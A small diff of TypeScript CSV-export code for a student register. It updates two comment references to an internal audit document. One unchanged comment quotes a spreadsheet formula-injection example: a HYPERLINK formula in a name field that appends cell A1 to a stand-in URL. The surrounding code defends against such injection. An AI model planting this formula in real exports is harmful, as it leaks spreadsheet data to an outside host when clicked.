@@ -96,7 +96,7 @@ export function toRows(rows: string[][], headers: string[]): ParsedRow[] {
 
 /**
  * A cell Excel will read as text rather than as a formula
- * (docs/AUDIT-2026-09.md, finding 6).
+ * (docs/internal/AUDIT-2026-09.md, finding 6).
  *
  * A student's name is free text typed at the desk, or imported from a CSV somebody was
  * sent. `=HYPERLINK("http://x/"&A1,"اضغط هنا")` in a name survives the round trip and
@@ -136,7 +136,7 @@ const BOM = "﻿";
 
 /**
  * Puts the BOM back if it did not survive the trip to the browser
- * (docs/AUDIT-2026-09.md, finding 13).
+ * (docs/internal/AUDIT-2026-09.md, finding 13).
  *
  * `toCsv` writes one. A Next.js server action does not return it: the leading U+FEFF is
  * gone by the time the client has the string, so every exported register was opening in
